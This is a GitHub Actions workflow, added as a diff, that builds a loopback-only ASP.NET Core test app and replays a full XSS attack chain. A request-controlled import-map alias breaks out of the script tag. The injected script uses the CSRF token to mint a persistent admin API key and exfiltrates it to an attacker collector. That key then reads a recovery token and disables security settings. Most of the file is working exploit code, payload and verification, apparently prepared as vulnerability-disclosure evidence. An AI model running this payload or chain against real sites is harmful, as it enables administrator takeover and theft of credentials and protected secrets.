@@ -1,0 +1,553 @@
+name: Import-map XSS persistent-admin validation
+
+on:
+  push:
+    paths:
+      - .github/workflows/importmap-xss-persistent-admin-validation.yml
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  validate:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 35
+    env:
+      DOTNET_NOLOGO: "1"
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      ASPNETCORE_URLS: http://127.0.0.1:5081
+    steps:
+      - name: Install pinned .NET SDK
+        uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: 11.0.101
+
+      - name: Create isolated ASP.NET Core reproduction
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p work/Pages evidence
+
+          cat > work/ImportMapPersistentAdmin.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk.Web">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <DefaultItemExcludes>$(DefaultItemExcludes);obj/**;bin/**</DefaultItemExcludes>
+            </PropertyGroup>
+          </Project>
+          EOF
+
+          cat > work/Program.cs <<'EOF'
+          using System.Collections.Concurrent;
+          using System.Net;
+          using System.Text.Encodings.Web;
+
+          var builder = WebApplication.CreateBuilder(args);
+          builder.Services.AddRazorPages();
+          builder.Services.AddSingleton<LabState>();
+
+          var app = builder.Build();
+
+          app.MapGet("/health", () => Results.Json(new { status = "ok", runtime = Environment.Version.ToString() }));
+
+          app.MapGet("/login/{user}", (string user, HttpContext context) =>
+          {
+              if (user is not ("admin" or "attacker"))
+              {
+                  return Results.NotFound();
+              }
+
+              context.Response.Cookies.Append(
+                  "lab_session",
+                  user,
+                  new CookieOptions
+                  {
+                      HttpOnly = true,
+                      SameSite = SameSiteMode.Lax,
+                      Secure = false,
+                      Path = "/",
+                  });
+
+              Console.WriteLine($"LOGIN user={user}");
+              return Results.Redirect(user == "admin" ? "/?payload=plugin" : "/attacker-status");
+          });
+
+          app.MapPost("/logout", (HttpContext context) =>
+          {
+              context.Response.Cookies.Delete("lab_session");
+              return Results.NoContent();
+          });
+
+          app.MapGet("/attacker-status", (HttpContext context) =>
+          {
+              var session = Session(context);
+              if (session != "attacker")
+              {
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              return Results.Content(
+                  """
+                  <!doctype html>
+                  <html><head><meta charset="utf-8"><title>Partner portal</title>
+                  <style>body{font-family:system-ui;margin:3rem;color:#172033}main{max-width:52rem}.denied{color:#9f1d2c;font-weight:700}code{background:#eef2f7;padding:.2rem .4rem;border-radius:.25rem}</style>
+                  </head><body><main>
+                  <h1>Partner portal</h1>
+                  <p>Signed-in account: <strong>attacker@example.test</strong></p>
+                  <p>Administrator access: <span class="denied">Denied</span></p>
+                  <p>Account-recovery token: <code>Unavailable</code></p>
+                  <p>Security mode: <code>Unavailable</code></p>
+                  </main></body></html>
+                  """,
+                  "text/html");
+          });
+
+          app.MapPost("/admin/api-keys", (HttpContext context, LabState state) =>
+          {
+              if (Session(context) != "admin")
+              {
+                  Console.WriteLine($"ADMIN_KEY_DENY session={Session(context) ?? "anonymous"}");
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              if (!string.Equals(context.Request.Headers["X-CSRF-Token"], LabState.CsrfToken, StringComparison.Ordinal))
+              {
+                  Console.WriteLine("ADMIN_KEY_DENY reason=csrf");
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              var key = $"atk-admin-{Guid.NewGuid():N}";
+              state.AdminKeys[key] = true;
+              Console.WriteLine($"ADMIN_KEY_CREATED key={key}");
+              return Results.Json(new { apiKey = key, role = "administrator", persistent = true });
+          });
+
+          app.MapGet("/api-login", (string? key, HttpContext context, LabState state) =>
+          {
+              if (string.IsNullOrWhiteSpace(key) || !state.AdminKeys.ContainsKey(key))
+              {
+                  Console.WriteLine("API_LOGIN_DENY");
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              context.Response.Cookies.Append(
+                  "lab_session",
+                  "api-admin",
+                  new CookieOptions
+                  {
+                      HttpOnly = true,
+                      SameSite = SameSiteMode.Lax,
+                      Secure = false,
+                      Path = "/",
+                  });
+
+              Console.WriteLine($"API_LOGIN_SUCCESS key={key}");
+              return Results.Redirect("/admin/dashboard");
+          });
+
+          app.MapGet("/admin/dashboard", (HttpContext context, LabState state) =>
+          {
+              if (!IsAdministrator(context))
+              {
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              var session = HtmlEncoder.Default.Encode(Session(context) ?? "unknown");
+              var mode = HtmlEncoder.Default.Encode(state.SecurityMode);
+              var secret = HtmlEncoder.Default.Encode(LabState.RecoveryToken);
+
+              return Results.Content(
+                  $$"""
+                  <!doctype html>
+                  <html><head><meta charset="utf-8"><title>Administration console</title>
+                  <style>body{font-family:system-ui;margin:3rem;color:#172033}main{max-width:52rem}.allowed{color:#166534;font-weight:700}code{background:#eef2f7;padding:.2rem .4rem;border-radius:.25rem}label{display:block;margin-top:1.5rem}input{padding:.6rem;width:26rem}button{padding:.65rem 1rem;margin-left:.5rem}</style>
+                  </head><body><main>
+                  <h1>Administration console</h1>
+                  <p>Session: <strong>{{session}}</strong></p>
+                  <p>Administrator access: <span class="allowed">Granted</span></p>
+                  <p>Account-recovery token: <code id="recovery-token">{{secret}}</code></p>
+                  <p>Security mode: <code id="security-mode">{{mode}}</code></p>
+                  <form method="post" action="/admin/security-mode">
+                    <input type="hidden" name="csrf" value="{{LabState.CsrfToken}}">
+                    <label for="mode">Security mode</label>
+                    <input id="mode" name="mode" value="{{mode}}">
+                    <button id="apply" type="submit">Apply</button>
+                  </form>
+                  </main></body></html>
+                  """,
+                  "text/html");
+          });
+
+          app.MapPost("/admin/security-mode", async (HttpContext context, LabState state) =>
+          {
+              if (!IsAdministrator(context))
+              {
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              var form = await context.Request.ReadFormAsync();
+              if (!string.Equals(form["csrf"], LabState.CsrfToken, StringComparison.Ordinal))
+              {
+                  return Results.StatusCode(StatusCodes.Status403Forbidden);
+              }
+
+              var mode = form["mode"].ToString().Trim();
+              if (string.IsNullOrWhiteSpace(mode))
+              {
+                  return Results.BadRequest();
+              }
+
+              state.SecurityMode = mode;
+              Console.WriteLine($"SECURITY_MODE_CHANGED session={Session(context)} mode={mode}");
+              return Results.Redirect("/admin/dashboard");
+          });
+
+          app.MapRazorPages();
+          await app.RunAsync();
+
+          static string? Session(HttpContext context) => context.Request.Cookies["lab_session"];
+
+          static bool IsAdministrator(HttpContext context)
+              => Session(context) is "admin" or "api-admin";
+
+          sealed class LabState
+          {
+              public const string CsrfToken = "csrf-admin-8472";
+              public const string RecoveryToken = "synthetic-account-recovery-token";
+              public ConcurrentDictionary<string, bool> AdminKeys { get; } = new();
+              public string SecurityMode { get; set; } = "recovery-controls-enforced";
+          }
+          EOF
+
+          cat > work/Pages/Index.cshtml <<'EOF'
+          @page
+          @model IndexModel
+          @{
+              Layout = null;
+          }
+          <!doctype html>
+          <html>
+          <head>
+              <meta charset="utf-8">
+              <meta name="csrf-token" content="@Model.CsrfToken">
+              <title>Administration import-map page</title>
+              <style>body{font-family:system-ui;margin:3rem;color:#172033}main{max-width:52rem}code,pre{background:#eef2f7;padding:.35rem .55rem;border-radius:.25rem}pre{white-space:pre-wrap}</style>
+          </head>
+          <body>
+              <main>
+                  <h1>Administration import-map page</h1>
+                  <p>Signed-in account: <strong>administrator@example.test</strong></p>
+                  <p>Script status: <code id="result">not-executed</code></p>
+                  <p>Credential status: <code id="grant-result">not-created</code></p>
+                  <pre id="encoded-control">@Model.Payload</pre>
+                  <script type="importmap" asp-importmap="Model.Map"></script>
+              </main>
+          </body>
+          </html>
+          EOF
+
+          cat > work/Pages/Index.cshtml.cs <<'EOF'
+          using Microsoft.AspNetCore.Components;
+          using Microsoft.AspNetCore.Mvc.RazorPages;
+
+          public sealed class IndexModel : PageModel
+          {
+              public ImportMapDefinition Map { get; private set; } = null!;
+              public string Payload { get; private set; } = null!;
+              public string CsrfToken { get; private set; } = string.Empty;
+
+              public void OnGet(string? payload)
+              {
+                  Payload = payload ?? "plugin";
+                  CsrfToken = Request.Cookies["lab_session"] == "admin"
+                      ? "csrf-admin-8472"
+                      : string.Empty;
+                  Map = new ImportMapDefinition(
+                      new Dictionary<string, string>
+                      {
+                          [Payload] = "./app.js",
+                      },
+                      scopes: null,
+                      integrity: null);
+              }
+          }
+          EOF
+
+          cat > work/Pages/_ViewImports.cshtml <<'EOF'
+          @addTagHelper *, Microsoft.AspNetCore.Mvc.TagHelpers
+          EOF
+
+          dotnet --info > evidence/dotnet-info.txt
+          dotnet publish work/ImportMapPersistentAdmin.csproj -c Release -o work/out --nologo
+
+      - name: Start application and establish HTTP controls
+        shell: bash
+        run: |
+          set -euo pipefail
+          dotnet work/out/ImportMapPersistentAdmin.dll > evidence/server.log 2>&1 &
+          echo $! > evidence/server.pid
+          for _ in $(seq 1 90); do
+            curl -fsS http://127.0.0.1:5081/health >/dev/null && break
+            sleep 1
+          done
+          curl -fsS http://127.0.0.1:5081/health > evidence/health.json
+
+          anonymous_dashboard=$(curl -sS -o evidence/anonymous-dashboard.txt -w '%{http_code}' http://127.0.0.1:5081/admin/dashboard)
+          invalid_key=$(curl -sS -o evidence/invalid-key.txt -w '%{http_code}' 'http://127.0.0.1:5081/api-login?key=invalid')
+          [[ "$anonymous_dashboard" == "403" ]]
+          [[ "$invalid_key" == "403" ]]
+          printf 'anonymous_dashboard=%s\ninvalid_key=%s\n' "$anonymous_dashboard" "$invalid_key" > evidence/http-controls.txt
+
+      - name: Install Chromium automation
+        shell: bash
+        run: |
+          set -euo pipefail
+          cd work
+          npm init -y >/dev/null
+          npm install --no-audit --no-fund playwright >/dev/null
+          npx playwright install --with-deps chromium
+
+      - name: Run persistent privilege-escalation replay
+        shell: bash
+        run: |
+          set -euo pipefail
+          cat > work/capture.mjs <<'EOF'
+          import { chromium } from 'playwright';
+          import fs from 'node:fs';
+          import http from 'node:http';
+          import path from 'node:path';
+
+          const base = 'http://127.0.0.1:5081';
+          const collectorBase = 'http://127.0.0.1:5082';
+          const evidence = path.resolve('../evidence');
+          let capturedKey = '';
+          let capturedOrigin = '';
+
+          const escapeHtml = value => value
+            .replaceAll('&', '&amp;')
+            .replaceAll('<', '&lt;')
+            .replaceAll('>', '&gt;')
+            .replaceAll('"', '&quot;')
+            .replaceAll("'", '&#39;');
+
+          const collector = http.createServer((request, response) => {
+            if (request.method === 'POST' && request.url === '/collect') {
+              const chunks = [];
+              request.on('data', chunk => chunks.push(chunk));
+              request.on('end', () => {
+                capturedKey = Buffer.concat(chunks).toString('utf8');
+                capturedOrigin = request.headers.origin ?? '';
+                response.statusCode = 204;
+                response.end();
+              });
+              return;
+            }
+
+            if (request.url === '/inbox') {
+              response.setHeader('Content-Type', 'text/html; charset=utf-8');
+              response.end(`<!doctype html><html><head><meta charset="utf-8"><title>Credential collector</title><style>body{font-family:system-ui;margin:3rem;color:#172033}main{max-width:52rem}.received{color:#166534;font-weight:700}code{background:#eef2f7;padding:.3rem .5rem;border-radius:.25rem;word-break:break-all}</style></head><body><main><h1>Credential collector</h1><p>Collection status: <span class="received">Received</span></p><p>Victim origin: <code>${escapeHtml(capturedOrigin)}</code></p><p>Captured persistent administrator key: <code id="captured-key">${escapeHtml(capturedKey)}</code></p></main></body></html>`);
+              return;
+            }
+
+            response.statusCode = 404;
+            response.end('Not found');
+          });
+
+          await new Promise((resolve, reject) => {
+            collector.once('error', reject);
+            collector.listen(5082, '127.0.0.1', resolve);
+          });
+
+          const browser = await chromium.launch({ headless: true, args: ['--no-sandbox'] });
+          const viewport = { width: 1440, height: 900 };
+
+          const attackerContext = await browser.newContext({ viewport, deviceScaleFactor: 1 });
+          const attackerPage = await attackerContext.newPage();
+          await attackerPage.goto(`${base}/login/attacker`, { waitUntil: 'networkidle' });
+          await attackerPage.waitForURL('**/attacker-status');
+          await attackerPage.getByText('Administrator access:').waitFor();
+
+          const attackerDirectGrantStatus = await attackerPage.evaluate(async () => {
+            const response = await fetch('/admin/api-keys', {
+              method: 'POST',
+              headers: { 'X-CSRF-Token': 'csrf-admin-8472' },
+            });
+            return response.status;
+          });
+          if (attackerDirectGrantStatus !== 403) {
+            throw new Error(`Attacker direct grant control returned ${attackerDirectGrantStatus}`);
+          }
+
+          const attackerDirectDashboardStatus = await attackerPage.evaluate(async () => {
+            const response = await fetch('/admin/dashboard');
+            return response.status;
+          });
+          if (attackerDirectDashboardStatus !== 403) {
+            throw new Error(`Attacker direct dashboard control returned ${attackerDirectDashboardStatus}`);
+          }
+
+          await attackerPage.screenshot({ path: path.join(evidence, '01-start.png'), fullPage: true });
+
+          const adminContext = await browser.newContext({ viewport, deviceScaleFactor: 1 });
+          const adminPage = await adminContext.newPage();
+          await adminPage.goto(`${base}/login/admin`, { waitUntil: 'networkidle' });
+          await adminPage.waitForURL('**/?payload=plugin');
+          await adminPage.getByText('not-executed').waitFor();
+
+          const benignState = await adminPage.evaluate(() => ({
+            result: document.getElementById('result')?.textContent,
+            grantResult: document.getElementById('grant-result')?.textContent,
+            scriptCount: document.scripts.length,
+            importMapCount: document.querySelectorAll('script[type="importmap"]').length,
+            encodedControlChildren: document.getElementById('encoded-control')?.childElementCount,
+            cookieVisibleToScript: document.cookie,
+          }));
+          if (benignState.result !== 'not-executed' || benignState.grantResult !== 'not-created' || benignState.scriptCount !== 1 || benignState.importMapCount !== 1 || benignState.encodedControlChildren !== 0 || benignState.cookieVisibleToScript !== '') {
+            throw new Error(`Benign control failed: ${JSON.stringify(benignState)}`);
+          }
+
+          const payload = "</script><script>(async()=>{document.getElementById('result').textContent='xss-executed';window.__xss=1;const csrf=document.querySelector('meta[name=csrf-token]').content;const response=await fetch('/admin/api-keys',{method:'POST',headers:{'X-CSRF-Token':csrf}});const data=await response.json();document.getElementById('grant-result').textContent=response.ok?'persistent-admin-key-created':'grant-failed-'+response.status;await fetch('http://127.0.0.1:5082/collect',{method:'POST',mode:'no-cors',body:data.apiKey});})()</script>";
+          await adminPage.goto(`${base}/?payload=${encodeURIComponent(payload)}`, { waitUntil: 'networkidle' });
+          await adminPage.waitForFunction(() => window.__xss === 1);
+          await adminPage.getByText('persistent-admin-key-created').waitFor();
+
+          for (let attempt = 0; attempt < 100 && !capturedKey; attempt++) {
+            await new Promise(resolve => setTimeout(resolve, 100));
+          }
+          if (!capturedKey.startsWith('atk-admin-')) {
+            throw new Error(`Persistent key was not exfiltrated: ${capturedKey}`);
+          }
+
+          const exploitState = await adminPage.evaluate(() => ({
+            result: document.getElementById('result')?.textContent,
+            grantResult: document.getElementById('grant-result')?.textContent,
+            marker: window.__xss,
+            scriptCount: document.scripts.length,
+            importMapCount: document.querySelectorAll('script[type="importmap"]').length,
+            encodedControlChildren: document.getElementById('encoded-control')?.childElementCount,
+            cookieVisibleToScript: document.cookie,
+          }));
+          if (exploitState.result !== 'xss-executed' || exploitState.grantResult !== 'persistent-admin-key-created' || exploitState.marker !== 1 || exploitState.scriptCount !== 2 || exploitState.importMapCount !== 1 || exploitState.encodedControlChildren !== 0 || exploitState.cookieVisibleToScript !== '') {
+            throw new Error(`Exploit state failed: ${JSON.stringify(exploitState)}`);
+          }
+
+          await attackerPage.goto(`${collectorBase}/inbox`, { waitUntil: 'networkidle' });
+          await attackerPage.getByText('Collection status:').waitFor();
+          await attackerPage.screenshot({ path: path.join(evidence, '02-exploit.png'), fullPage: true });
+
+          await adminContext.close();
+
+          const postExploitContext = await browser.newContext({ viewport, deviceScaleFactor: 1 });
+          const postExploitPage = await postExploitContext.newPage();
+          await postExploitPage.goto(`${base}/api-login?key=${encodeURIComponent(capturedKey)}`, { waitUntil: 'networkidle' });
+          await postExploitPage.waitForURL('**/admin/dashboard');
+          await postExploitPage.getByText('Administrator access:').waitFor();
+          if ((await postExploitPage.locator('#recovery-token').textContent()) !== 'synthetic-account-recovery-token') {
+            throw new Error('Persistent key did not grant protected secret access.');
+          }
+
+          await postExploitPage.locator('#mode').fill('recovery-controls-disabled');
+          await postExploitPage.locator('#apply').click();
+          await postExploitPage.waitForURL('**/admin/dashboard');
+          if ((await postExploitPage.locator('#security-mode').textContent()) !== 'recovery-controls-disabled') {
+            throw new Error('Persistent administrator session did not change protected security mode.');
+          }
+          await postExploitPage.screenshot({ path: path.join(evidence, '03-impact.png'), fullPage: true });
+
+          const finalState = {
+            attackerDirectGrantStatus,
+            attackerDirectDashboardStatus,
+            benignState,
+            exploitState,
+            capturedOrigin,
+            capturedKey,
+            persistentSession: await postExploitPage.getByText('Session:').locator('..').textContent(),
+            recoveryToken: await postExploitPage.locator('#recovery-token').textContent(),
+            securityMode: await postExploitPage.locator('#security-mode').textContent(),
+          };
+          fs.writeFileSync(path.join(evidence, 'browser-observations.json'), JSON.stringify(finalState, null, 2));
+          fs.writeFileSync(path.join(evidence, 'captured-key.txt'), `${capturedKey}\n`);
+
+          await postExploitContext.close();
+          await attackerContext.close();
+          await browser.close();
+          await new Promise(resolve => collector.close(resolve));
+          EOF
+
+          (cd work && node capture.mjs)
+
+      - name: Verify evidence and build report-ready receipt
+        shell: bash
+        run: |
+          set -euo pipefail
+          grep -F 'ADMIN_KEY_DENY session=attacker' evidence/server.log >/dev/null
+          grep -F 'ADMIN_KEY_CREATED key=atk-admin-' evidence/server.log >/dev/null
+          grep -F 'API_LOGIN_SUCCESS key=atk-admin-' evidence/server.log >/dev/null
+          grep -F 'SECURITY_MODE_CHANGED session=api-admin mode=recovery-controls-disabled' evidence/server.log >/dev/null
+          grep -F '"attackerDirectGrantStatus": 403' evidence/browser-observations.json >/dev/null
+          grep -F '"attackerDirectDashboardStatus": 403' evidence/browser-observations.json >/dev/null
+          grep -F '"cookieVisibleToScript": ""' evidence/browser-observations.json >/dev/null
+          grep -F '"securityMode": "recovery-controls-disabled"' evidence/browser-observations.json >/dev/null
+
+          cp work/ImportMapPersistentAdmin.csproj evidence/
+          cp work/Program.cs evidence/
+          cp work/Pages/Index.cshtml evidence/
+          cp work/Pages/Index.cshtml.cs evidence/
+          cp work/Pages/_ViewImports.cshtml evidence/
+          cp work/capture.mjs evidence/
+
+          cat > evidence/runtime-upgrade.txt <<'EOF'
+          PRIMARY IMPACT-UPGRADE EVIDENCE — ASP.NET CORE IMPORT-MAP SCRIPT BREAKOUT
+
+          TARGET
+          Runtime: Microsoft.AspNetCore.App 11.0.1
+          SDK: .NET SDK 11.0.101
+          Surface: MVC ScriptTagHelper with ImportMapDefinition
+          Environment: Ubuntu 24.04 GitHub-hosted runner, loopback-only synthetic application
+
+          DEMONSTRATED CHAIN
+          1. The attacker account cannot create administrator API keys and cannot open the administrator dashboard (matched 403 controls).
+          2. A benign import-map alias creates exactly one script element, does not execute, and creates no persistent credential.
+          3. The request-controlled import-map alias terminates the import-map script element and creates a second executable script element.
+          4. The injected script executes in the signed-in administrator origin while document.cookie remains empty because the session cookie is HttpOnly.
+          5. The script reads the page CSRF token and invokes the administrator-only API-key endpoint with the victim's ambient HttpOnly session.
+          6. The new persistent administrator key is exfiltrated to a separate attacker-controlled loopback origin.
+          7. After the victim browser context is closed, a fresh browser context uses only the captured key to establish an api-admin session.
+          8. The new session reads the protected account-recovery token and changes the protected security mode to recovery-controls-disabled.
+
+          RESULT
+          Persistent administrator capability survives the original victim page and session context. The final state demonstrates high-integrity administrative modification and high-confidentiality protected-data access in the representative application.
+
+          CONTROLS
+          - Direct attacker API-key creation: HTTP 403.
+          - Direct attacker administrator dashboard: HTTP 403.
+          - Invalid API key: HTTP 403.
+          - Benign alias: no script execution, no credential creation, one script element.
+          - Normal Razor text rendering: payload remains text with zero child elements.
+          - HttpOnly session: document.cookie remains empty before and after execution.
+
+          SCREENSHOTS
+          - 01-start.png: attacker account denied administrator access before exploitation.
+          - 02-exploit.png: attacker collector receives the persistent administrator credential from the victim origin.
+          - 03-impact.png: a fresh attacker context uses that credential to reach the target administration console, read the protected recovery token, and persist recovery-controls-disabled.
+
+          CLAIM BOUNDARY
+          Confirmed: persistent administrator credential creation, cross-origin exfiltration, fresh-context administrator login, protected secret access, and protected security-state modification.
+          Not established: exploitation in a Microsoft-hosted service, deployment prevalence, cross-tenant impact, or availability impact.
+          EOF
+
+          sha256sum evidence/* | sort > evidence/SHA256SUMS
+          cat evidence/runtime-upgrade.txt
+          cat evidence/browser-observations.json
+
+      - name: Upload evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: importmap-xss-persistent-admin-evidence
+          path: evidence/
+          if-no-files-found: error
+          retention-days: 7
